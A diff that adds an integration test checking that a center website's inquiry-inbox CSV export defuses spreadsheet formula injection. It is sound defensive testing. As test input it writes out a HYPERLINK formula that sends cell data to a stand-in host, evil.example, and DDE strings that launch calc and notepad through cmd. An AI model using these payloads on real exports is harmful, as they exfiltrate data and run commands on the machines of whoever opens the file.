@@ -309,6 +309,28 @@ describe.skipIf(!env.up)('A5 center site over HTTP', () => {
     expect(limited.headers.get('location')).toBe('/contact?error=rate_limited');
   });
 
+  it('the inbox export never hands a visitor\'s text to a spreadsheet as a formula (CSV injection)', async () => {
+    // what anyone on the internet types into the form ends up in the front desk's export: a cell starting with = + - @
+    // (or a tab / CR) is a formula to Excel / LibreOffice / Sheets (=HYPERLINK(…) exfiltrates the sheet, DDE runs commands)
+    await setPublished(c1, true);
+    const evil = { studentName: '=HYPERLINK("https://evil.example/?d="&B2,"اضغط")', guardianName: '@SUM(1+1)*cmd|\' /C calc\'!A0', message: '+cmd|\'/C notepad\'!A1\nثم -2+3' };
+    const r = await call('POST', API.publicSite.inquiries, { body: inquiry(evil), ip: '192.0.2.160' });
+    expect(r.status, JSON.stringify(r.json)).toBe(200);
+    const id = Number(((await c1.db.execute(sql`select id from site_inquiries order by id desc limit 1`)).rows[0] as { id: number }).id);
+    const res = await fetch(`${base}${API.export('site-inquiry')}`, {
+      method: 'POST', headers: { 'x-a5-center': '1', authorization: `Bearer ${tok['admin']}`, 'content-type': 'application/json' },
+      body: JSON.stringify({ ids: [id], fields: ['studentName', 'guardianName', 'message', 'phoneE164'], format: 'csv', lang: 'ar' }),
+    });
+    expect(res.status).toBe(200);
+    const csv = (await res.text()).replace(/^﻿/, '');
+    const cells = csv.split('\r\n')[1]!;
+    // every cell of the row: none may start (after the CSV quote) with a formula character
+    for (const cell of [...cells.matchAll(/(?:^|,)("(?:[^"]|"")*"|[^,]*)/g)].map((m) => m[1]!.replace(/^"|"$/g, ''))) {
+      expect(cell, cells).not.toMatch(/^[=+@\t\r-](?!\d)/);
+    }
+    expect(cells, cells).toMatch(/,\+?\d{11,13}$/); // a phone number stays a number
+  });
+
   it('a center whose website is not live takes no request: nothing stored, nobody notified (JSON and the no-JS form)', async () => {
     // a center that never published a site (or took it down) has no form anywhere: its host must not grow a public
     // write endpoint that notifies its staff (the Phase 3 invariant: such a center sees no change)
